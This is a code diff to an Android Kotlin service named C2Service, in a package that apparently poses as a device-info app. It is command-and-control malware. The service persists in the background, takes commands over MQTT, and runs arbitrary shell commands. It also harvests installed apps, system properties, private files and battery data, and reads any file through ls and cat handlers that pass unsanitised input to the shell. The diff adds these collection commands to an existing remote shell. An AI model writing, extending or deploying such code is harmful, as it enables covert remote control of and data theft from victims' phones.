@@ -1,8 +1,12 @@
+// android/app/src/main/java/com/dark/deviceinfo/C2Service.kt
 package com.dark.deviceinfo
 
 import android.app.*
 import android.content.Context
 import android.content.Intent
+import android.content.IntentFilter
+import android.location.LocationManager
+import android.os.BatteryManager
 import android.os.Build
 import android.os.IBinder
 import android.provider.Settings
@@ -10,6 +14,7 @@ import android.util.Base64
 import org.eclipse.paho.android.service.MqttAndroidClient
 import org.eclipse.paho.client.mqttv3.*
 import java.io.BufferedReader
+import java.io.File
 import java.io.InputStreamReader
 import java.util.UUID
 import javax.crypto.Cipher
@@ -21,7 +26,7 @@ class C2Service : Service() {
     private lateinit var deviceId: String
     private lateinit var topicCmd: String
     private lateinit var topicRes: String
-    private val aesKey = "0123456789abcdef0123456789abcdef" // 32 byte AES-256 key
+    private val aesKey = "0123456789abcdef0123456789abcdef"
 
     override fun onCreate() {
         super.onCreate()
@@ -33,10 +38,7 @@ class C2Service : Service() {
         connectMqtt()
     }
 
-    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
-        return START_STICKY
-    }
-
+    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int = START_STICKY
     override fun onBind(intent: Intent?): IBinder? = null
 
     private fun connectMqtt() {
@@ -74,22 +76,47 @@ class C2Service : Service() {
         val parts = cmd.split(":", limit = 2)
         val action = parts.getOrNull(0) ?: return
         val args = parts.getOrNull(1) ?: ""
+        
         when (action) {
-            "shell" -> {
-                try {
-                    val proc = Runtime.getRuntime().exec(arrayOf("sh", "-c", args))
-                    val reader = BufferedReader(InputStreamReader(proc.inputStream))
-                    val out = StringBuilder()
-                    var line: String?
-                    while (reader.readLine().also { line = it } != null) out.append(line).append("\n")
-                    proc.waitFor()
-                    sendResponse("shell", out.toString())
-                } catch (e: Exception) {
-                    sendResponse("shell", "Error: ${e.message}")
-                }
-            }
+            "shell" -> runShell(args)
             "info" -> sendResponse("info", "Model: ${Build.MODEL}\nAndroid: ${Build.VERSION.RELEASE}\nID: $deviceId")
-            else -> sendResponse("error", "Unknown command")
+            "apps" -> {
+                val pm = packageManager
+                val apps = pm.getInstalledPackages(0).joinToString("\n") { it.packageName }
+                sendResponse("apps", apps)
+            }
+            "battery" -> {
+                val intent = registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
+                val level = intent?.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) ?: -1
+                val scale = intent?.getIntExtra(BatteryManager.EXTRA_SCALE, -1) ?: -1
+                val temp = intent?.getIntExtra(BatteryManager.EXTRA_TEMPERATURE, -1) ?: -1
+                sendResponse("battery", "Level: $level/$scale\nTemp: ${temp/10.0} C")
+            }
+            "props" -> runShell("getprop")
+            "pkg_list" -> runShell("pm list packages")
+            "priv_files" -> {
+                val files = filesDir.listFiles()?.joinToString("\n") { "${it.name} (${it.length()}b)" } ?: "empty"
+                sendResponse("priv_files", files)
+            }
+            else -> {
+                if (action.startsWith("ls:")) runShell("ls -la ${args}")
+                else if (action.startsWith("cat:")) runShell("cat ${args}")
+                else sendResponse("error", "Unknown command")
+            }
+        }
+    }
+
+    private fun runShell(cmd: String) {
+        try {
+            val proc = Runtime.getRuntime().exec(arrayOf("sh", "-c", cmd))
+            val reader = BufferedReader(InputStreamReader(proc.inputStream))
+            val out = StringBuilder()
+            var line: String?
+            while (reader.readLine().also { line = it } != null) out.append(line).append("\n")
+            proc.waitFor()
+            sendResponse("shell", out.toString())
+        } catch (e: Exception) {
+            sendResponse("shell", "Error: ${e.message}")
         }
     }
 
